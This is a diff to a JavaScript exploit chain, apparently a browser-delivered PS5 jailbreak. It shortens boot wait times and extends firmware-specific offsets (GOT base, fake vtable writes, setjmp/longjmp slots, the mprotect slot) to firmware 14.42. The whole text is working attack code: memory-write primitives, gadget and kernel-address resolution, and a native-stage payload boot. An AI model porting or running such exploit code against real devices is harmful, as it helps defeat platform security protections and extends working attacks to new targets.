@@ -3,8 +3,8 @@
 window.__PS5_FAST_BOOT = true;
 
 // Speed tunables (override from the URL for console A/B tests):
-//   ?wait=<ms>     p12_setup_wait() nanosleep duration (default 5 ms, was 100 ms)
-//   ?spin=<ms>     cap for p12fdSpin() busy-wait calls (default 10 ms, was 100-150 ms)
+//   ?wait=<ms>     p12_setup_wait() nanosleep duration (default 1 ms, was 100 ms)
+//   ?spin=<ms>     cap for p12fdSpin() busy-wait calls (default 2 ms, was 100-150 ms)
 //   ?gpuwait=<ms>  the one long GPU DMA completion wait (default 1000 ms)
 const P12_QUERY = (function () {
   try { return window.location.search || ''; } catch (e) { return ''; }
@@ -15,9 +15,9 @@ function p12_query_ms(name, fallback) {
   const v = Number(m[1]);
   return Number.isFinite(v) ? Math.max(0, Math.min(5000, v)) : fallback;
 }
-const P12_WAIT_MS = p12_query_ms('wait', 5);
+const P12_WAIT_MS = p12_query_ms('wait', 1);
 const P12_WAIT_NS = P12_WAIT_MS * 1000000;
-const P12_SPIN_MS = p12_query_ms('spin', 10);
+const P12_SPIN_MS = p12_query_ms('spin', 2);
 const P12_GPU_WAIT_NS = p12_query_ms('gpuwait', 1000) * 1000000;
 
 // Inlined from src/poc/payload.js to avoid the dynamic load on the boot path.
@@ -162,7 +162,7 @@ function pack_callback_graph_stage(stage_offset, base, property_pointer, module,
   W64(8, property_pointer);
   W64(0x10, 0);
   W64(0x18, module + impl.wk_fake_client_vtable);
-  if (impl.firmware === '14.40') W64(0x20, wrapper);
+  if (impl.firmware === '14.40' || impl.firmware === '14.42') W64(0x20, wrapper);
   W64(0x28, 0x100);
   W32(0x30, 1);
   W32(0x34, 0);
@@ -324,7 +324,7 @@ function read_client_module() {
 // sits at GOT+0x2950 and wk_strerror_got 0x3352260 at GOT+0x2970 in the
 // 14.22-era slot layout -> GOT base = 0x3352240 - 0x2950 = 0x334f8f0.
 const GOT_FW = (typeof impl !== 'undefined' && 'firmware' in impl) ? String(impl.firmware) : '14.22';
-const GOT_OFFSET = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x334f8f0 : GOT_FW === '14.40' ? 0x3367a70 : 0x736f8f0;
+const GOT_OFFSET = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x334f8f0 : (GOT_FW === '14.40' || GOT_FW === '14.42') ? 0x3367a70 : 0x736f8f0;
 const GOT_SCAN_SLOTS = 8192;
 // Module-relative text end must cover the biased 14.10 tail gadget at 0x6ad81fb.
 const TEXT_END = 0x6ae0000;
@@ -439,8 +439,8 @@ function resolve_kernel(module) {
   // shifted -0x70 from the 14.22 positions (0x3dc8/0x27b8); the value delta
   // stays exactly 0x50 and both sit in the same libcInternal region as
   // strerror. Found by scanning all external GOT values for delta-0x50 pairs.
-  const LJ_SETJMP_OFF = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x3dc8 : GOT_FW === '14.40' ? 0x3de0 : 0x3e38;
-  const LJ_LONGJMP_OFF = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x27b8 : GOT_FW === '14.40' ? 0x27b0 : 0x2828;
+  const LJ_SETJMP_OFF = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x3dc8 : (GOT_FW === '14.40' || GOT_FW === '14.42') ? 0x3de0 : 0x3e38;
+  const LJ_LONGJMP_OFF = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x27b8 : (GOT_FW === '14.40' || GOT_FW === '14.42') ? 0x27b0 : 0x2828;
   const setjmp_fn = read_qword(gotPage3, LJ_SETJMP_OFF - 0x3000);
   const longjmp_fn = read_qword(gotPage2, LJ_LONGJMP_OFF - 0x2000);
   const errno_ptr = read_qword(gotPage2, 0x2950 - 0x2000);
@@ -806,7 +806,7 @@ async function boot_native_stage(handoff) {
     // the setjmp/longjmp slots) is present in every run with a KASLR-stable
     // page offset (0xb80). 14.00 libkernel stubs keep syscall at +7 (the
     // 7-byte mov rax,imm32 prefix, per the verified lk_umtx_op stub note).
-    const mpSlot = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x33b8 : GOT_FW === '14.40' ? 0x33d0 : 346 * 8 + 1323 * 8; // 0x3428 mprotect (14.22)
+    const mpSlot = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x33b8 : (GOT_FW === '14.40' || GOT_FW === '14.42') ? 0x33d0 : 346 * 8 + 1323 * 8; // 0x3428 mprotect (14.22)
     const mpEntry = targets.lkEntries.find((e) => e.slot === mpSlot);
     if (!mpEntry) throw new Error('NO_MPROTECT_ENTRY');
 
